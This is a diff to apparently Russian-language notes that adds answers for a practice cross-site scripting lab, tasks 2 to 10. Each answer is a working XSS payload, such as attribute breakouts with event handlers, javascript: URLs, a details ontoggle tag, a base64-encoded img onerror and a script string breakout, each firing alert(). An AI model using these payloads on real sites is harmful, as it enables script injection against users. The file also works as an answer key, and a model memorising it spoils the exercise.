@@ -152,6 +152,55 @@ DOM: innerHTML после decode, hash #b64=
 Частый используемый параметр часто "q". ?q=
 
 ## TASK2
+```
+id=" onfocus=alert(1) autofocus="
+```
+
+## TASK3
+```
+javascript:alert(document.domain)
+```
+
+## TASK4
+```
+?c=<details open ontoggle=alert(1)>
+```
+Через раскрывающийся блок "details open"
+
+## TASK5
+```
+?color="red"><body onload=alert(1)>
+```
+body onload срабатывает при загрузке
+
+## TASK6
+```
+x" onerror=alert(1) x="
+<img src="/practice/assets/photo.jpg" alt="photo.jpg" width="120" height="80">
+<img src"x" payload x="
+```
+
+## TASK7
+```
+#b64=PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==
+```
+base64 
+
+## TASK8
+```
+DARK"}; alert(1); //
+```
+
+## TASK9
+```
+" onmouseover=alert(1) x="
+```
+
+## TASK10
+```
+javascript:alert(1)
+```
+
 
 
 
